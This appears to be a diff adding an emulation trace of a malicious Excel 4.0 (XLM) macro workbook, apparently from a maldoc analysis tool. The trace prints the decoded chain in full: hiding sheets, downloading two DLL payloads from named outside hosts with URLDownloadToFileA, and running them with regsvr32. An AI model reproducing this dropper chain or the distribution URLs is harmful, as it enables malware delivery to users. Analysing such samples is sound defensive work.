@@ -1,0 +1,30 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc4!BA7
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc4!BA7
+XLM:BA17                                         , FullEvaluation    , FORMULA("R",Doc3!AY16)
+XLM:BA18                                         , FullEvaluation    , FORMULA("nws.visionconsulting.ro/N1G1KCXA/dot.html",Doc3!AY13)
+XLM:BA19                                         , FullEvaluation    , FORMULA("URLDownloadToFileA",Doc3!AY11)
+XLM:BA20                                         , FullEvaluation    , FORMULA("L",Doc3!AY17)
+XLM:BA21                                         , FullEvaluation    , FORMULA("royalpalm.sparkblue.lk/vCNhYrq3Yg8/dot.html",Doc3!AY14)
+XLM:BA25                                         , FullEvaluation    , FORMULA("JJCCBB",Doc3!AY12)
+XLM:BA26                                         , FullEvaluation    , BG16()
+XLM:BG17                                         , PartialEvaluation , WORKBOOK.HIDE("Doc2",1)
+XLM:BG18                                         , PartialEvaluation , WORKBOOK.HIDE("Doc3",1)
+XLM:BG19                                         , PartialEvaluation , WORKBOOK.HIDE("Doc4",1)
+XLM:BG20                                         , FullEvaluation    , FORMULA("EXEC(""regsvr32 -s ""&""..\iroto.dll"")",Doc3!AW14)
+XLM:BG20                                         , FullEvaluation    , #NUM!
+XLM:BG21                                         , FullEvaluation    , FORMULA("EXEC(""regsvr32 -s ""&""..\iroto1.dll"")",Doc3!AW15)
+XLM:BG22                                         , FullEvaluation    , BD12()
+XLM:BD15                                         , FullEvaluation    , FORMULA("URLMon",Doc3!AY10)
+XLM:BD15                                         , FullEvaluation    , #NUM!
+XLM:BD16                                         , FullEvaluation    , FORMULA("CALL(""URLMon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://nws.visionconsulting.ro/N1G1KCXA/dot.html"",""..\iroto.dll"",0,0)",Doc3!AW10)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://nws.visionconsulting.ro/N1G1KCXA/dot.html","..\iroto.dll",0,0) -> 0 [PartialEvaluation]
+XLM:BD16                                         , FullEvaluation    , false
+XLM:BD17                                         , FullEvaluation    , FORMULA("CALL(""URLMon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://royalpalm.sparkblue.lk/vCNhYrq3Yg8/dot.html"",""..\iroto1.dll"",0,0)",Doc3!AW11)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://royalpalm.sparkblue.lk/vCNhYrq3Yg8/dot.html","..\iroto1.dll",0,0) -> 0 [PartialEvaluation]
+XLM:BD18                                         , FullEvaluation    , GOTO(Doc3!AW8)
+XLM:AW10                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"https://nws.visionconsulting.ro/N1G1KCXA/dot.html","..\iroto.dll",0,0)
+XLM:AW11                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"https://royalpalm.sparkblue.lk/vCNhYrq3Yg8/dot.html","..\iroto1.dll",0,0)
+XLM:AW14                                         , HostAction        , EXEC("regsvr32 -s ..\iroto.dll")
+XLM:AW15                                         , HostAction        , EXEC("regsvr32 -s ..\iroto1.dll")
+XLM:AW19                                         , End               , HALT()
